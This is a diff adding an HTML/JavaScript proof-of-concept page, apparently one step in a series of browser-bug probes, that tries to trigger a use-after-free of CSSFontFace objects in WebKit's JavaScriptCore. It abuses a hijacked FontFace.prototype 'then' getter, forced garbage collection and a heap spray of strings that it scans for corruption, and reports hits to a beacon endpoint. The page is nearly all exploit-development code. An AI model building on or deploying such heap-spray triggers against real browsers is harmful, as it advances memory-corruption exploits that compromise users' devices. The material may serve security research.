@@ -1,0 +1,218 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>V701 CSSFontFace - synchronous GC then spray</title></head>
+<body><pre id="out">V701 - spray in the SAME task right after a synchronous JSC collection (churn -> spray -> scan), instead of in the finalizer callback.</pre>
+<script>
+/* V701  (after V700: wrappers collected, but the in-finalizer spray was clean)
+ *
+ * V700 proved the JS FontFace wrappers are destroyed (alive=0, fin=256) and
+ * document.fonts.size drops to 0, yet a 54-string spray executed inside the
+ * FinalizationRegistry callback found nothing.
+ *
+ * Remaining readings:
+ *   (H2a) a Ref<CSSFontFace> survives in CSSFontFaceSet/StyleSheetContents, so
+ *         the C++ object is leaked and there is nothing to reclaim;
+ *   (H2b) the object IS freed during the GC sweep, but finalizer callbacks are
+ *         dispatched in a later task and engine teardown allocations already
+ *         reused the chunk before our spray.
+ *
+ * V701 tests (H2b). JSC performs a collection synchronously inside allocation,
+ * so when churn() returns the sweep has already run and the Ref has already
+ * been released. We then spray and scan in the SAME JS task, microseconds
+ * after the sweep, with no task dispatch in between.
+ *
+ * op=sync      : 256 FontFace add/delete, drop refs, then 30 rounds of
+ *                churn(8MB) -> spray 108 strings (96..512 step 16, K=4) -> scan
+ * op=syncstyle : the V696 trigger; in the then getter remove the style and
+ *                delete the face, flush, then the same 30-round loop
+ * op=ctl       : identical 30 rounds with no faces at all (spray canary sanity)
+ * op=reset     : clear v694..v701 once-guards
+ *
+ * A UTF-16 unit != 65 inside a sprayed string means the engine wrote into a
+ * string that took a freed CSSFontFace chunk.
+ * One shot per WebProcess.
+ */
+'use strict';
+var PARAM = {};
+try {
+  var parts = location.search.replace(/^\?/, '').split('&');
+  for (var qi = 0; qi < parts.length; qi++) {
+    if (!parts[qi]) continue;
+    var kv = parts[qi].split('=');
+    PARAM[kv[0]] = decodeURIComponent(kv[1] || '');
+  }
+} catch (e) {}
+
+var MODE = PARAM.op || 'ctl';
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+
+function st() {
+  try { if (window.localStorage) return window.localStorage; } catch (e) {}
+  try { if (window.sessionStorage) return window.sessionStorage; } catch (e) {}
+  return null;
+}
+var ST = st();
+function stGet(k) { try { return ST ? ST.getItem(k) : null; } catch (e) { return null; } }
+function stSet(k, v) { try { if (ST) ST.setItem(k, v); } catch (e) {} }
+
+function bks(tag, body) {
+  var u = '/beacon/V701-' + tag + '?d=' + encodeURIComponent(String(body == null ? '' : body).slice(0, 900)) + '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); } catch (e) {}
+}
+function clearOnce() {
+  var n = 0, pref = ['v694c_', 'v695c_', 'v696c_', 'v697c_', 'v698c_', 'v699c_', 'v700c_', 'v701c_'];
+  try {
+    var keys = [];
+    for (var k = 0; k < ST.length; k++) keys.push(ST.key(k));
+    for (var j = 0; j < keys.length; j++) {
+      for (var p = 0; p < pref.length; p++) {
+        if (keys[j] && keys[j].indexOf(pref[p]) === 0) { ST.removeItem(keys[j]); n++; break; }
+      }
+    }
+  } catch (e) {}
+  return n;
+}
+
+if (MODE === 'reset' || PARAM.reset === '1') {
+  bks('ORESET', 'cleared=' + clearOnce());
+  say('all guards cleared. Reload the index.');
+  bks('OSTEP', 'op=reset,done=1');
+} else {
+  var onceKey = 'v701c_' + MODE;
+  var once = PARAM.once === '1';
+  var blocked = false;
+  if (once) {
+    if (stGet(onceKey) === '1') blocked = true;
+    else stSet(onceKey, '1');
+  }
+
+  if (blocked) {
+    bks('OBLOCK', 'op=' + MODE);
+    say('BLOCKED (tap RESET)');
+  } else {
+    bks('OBOOT', 'op=' + MODE + ',once=' + (once ? 1 : 0));
+
+    var LENS = []; for (var ln = 96; ln <= 512; ln += 16) LENS.push(ln);
+    var K = 4;
+    var ROUNDS = 30;
+    var CHUNK = 4 * 1024 * 1024;
+
+    var map = [];
+    var done = false;
+    var totalSprayed = 0;
+    var hit = false;
+
+    function hx4(v) { var h = v.toString(16); while (h.length < 4) h = '0' + h; return h; }
+
+    say('ua=' + navigator.userAgent);
+    say('mode=' + MODE + '  lens=' + LENS.length + 'x' + K + '  rounds=' + ROUNDS);
+
+    function churn() {
+      var junk = new Uint8Array(CHUNK);
+      junk[0] = 1; junk[junk.length - 1] = 2;
+      var arr = new Array(40000);
+      for (var a = 0; a < arr.length; a += 997) arr[a] = { x: a };
+      junk = null; arr = null;
+    }
+
+    function sprayScan(round) {
+      var start = map.length;
+      for (var li = 0; li < LENS.length; li++) {
+        var len = LENS[li];
+        for (var k = 0; k < K; k++) map.push({ r: round, len: len, s: 'A'.repeat(len) });
+      }
+      totalSprayed += map.length - start;
+      var out = [];
+      for (var i = start; i < map.length; i++) {
+        var s = map[i].s, len = map[i].len, n = 0, first = -1;
+        for (var j = 0; j < len; j++) if (s.charCodeAt(j) !== 65) { n++; if (first < 0) first = j; }
+        if (n) {
+          var hex = '';
+          var stop = Math.min(len, first + 16);
+          for (var j = first; j < stop; j++) hex += hx4(s.charCodeAt(j));
+          out.push('r' + round + '-l' + len + '-o' + first + '-n' + n + '-' + hex);
+        }
+      }
+      if (out.length) {
+        hit = true;
+        bks('HIT', out.join('_').slice(0, 850));
+        say('HIT: ' + out.join(' '));
+        return true;
+      }
+      return false;
+    }
+
+    function loop(round) {
+      if (done || hit) return;
+      if (round >= ROUNDS) {
+        done = true;
+        bks('ALL-CLEAN', 'n=' + totalSprayed + ',rounds=' + ROUNDS + ',free=' + (MODE !== 'ctl' ? 1 : 0) + ',size=' + document.fonts.size);
+        say('ALL-CLEAN after ' + ROUNDS + ' rounds (' + totalSprayed + ' strings)');
+        bks('OSTEP', 'op=' + MODE + ',done=1');
+        return;
+      }
+      churn();
+      if (sprayScan(round)) { bks('OSTEP', 'op=' + MODE + ',done=1'); return; }
+      if (round % 5 === 4) bks('PROGRESS', 'r=' + (round + 1) + ',n=' + totalSprayed + ',size=' + document.fonts.size);
+      setTimeout(function () { loop(round + 1); }, 0);
+    }
+
+    function runSync() {
+      var N = 256, strong = [], faces = [];
+      for (var i = 0; i < N; i++) {
+        var f = new FontFace('w' + i, 'local(Arial)');
+        document.fonts.add(f);
+        faces.push(f);
+      }
+      bks('SETUP', 'added=' + document.fonts.size);
+      for (var i = 0; i < faces.length; i++) { try { document.fonts.delete(faces[i]); } catch (e) {} strong.push(faces[i]); }
+      strong = null; faces = null;
+      bks('BEFORE', 'size=' + document.fonts.size);
+      loop(0);
+    }
+
+    function runSyncStyle() {
+      var A = new FontFace('f0', 'local(Helvetica)', { unicodeRange: 'U+0041' });
+      document.fonts.add(A);
+      void A.loaded;
+      var styleEl = document.createElement('style');
+      styleEl.textContent = "@font-face { font-family: s0; src: local(Arial); unicode-range: U+0042; }";
+      document.head.appendChild(styleEl);
+      bks('SETUP', 'size=' + document.fonts.size);
+
+      var firedHere = false;
+      Object.defineProperty(FontFace.prototype, 'then', {
+        configurable: true,
+        get: function () {
+          if (firedHere) return undefined;
+          firedHere = true;
+          if (styleEl) { styleEl.remove(); styleEl.textContent = ''; styleEl = null; }
+          try { document.fonts.delete(this); } catch (e) {}
+          try { document.body.offsetHeight; } catch (e) {}
+          try { document.fonts.check('1em s0'); } catch (e) {}
+          bks('BEFORE', 'size=' + document.fonts.size);
+          loop(0);
+          return undefined;
+        },
+        set: function () {}
+      });
+      document.fonts.load('1em f0, s0', 'AB').then(function () { bks('RESOLVED', 'fired=1'); }, function (e) { bks('REJECTED', String(e && e.name)); });
+      setTimeout(function () { if (!firedHere) { bks('NOFIRE', 'trigger did not run'); bks('OSTEP', 'op=' + MODE + ',done=1'); } }, 2500);
+    }
+
+    function run() {
+      try {
+        if (MODE === 'sync') runSync();
+        else if (MODE === 'syncstyle') runSyncStyle();
+        else if (MODE === 'ctl') { bks('SETUP', 'no faces'); loop(0); }
+        else { bks('BADMODE', MODE); bks('OSTEP', 'op=' + MODE + ',done=1'); }
+      } catch (e) { bks('SETUP-ERR', String(e && e.name) + ':' + String(e && e.message).slice(0, 60)); bks('OSTEP', 'op=' + MODE + ',done=1'); }
+    }
+    if (document.readyState === 'complete' || document.readyState === 'interactive') setTimeout(run, 0);
+    else document.addEventListener('DOMContentLoaded', run);
+  }
+}
+</script>
+</body></html>
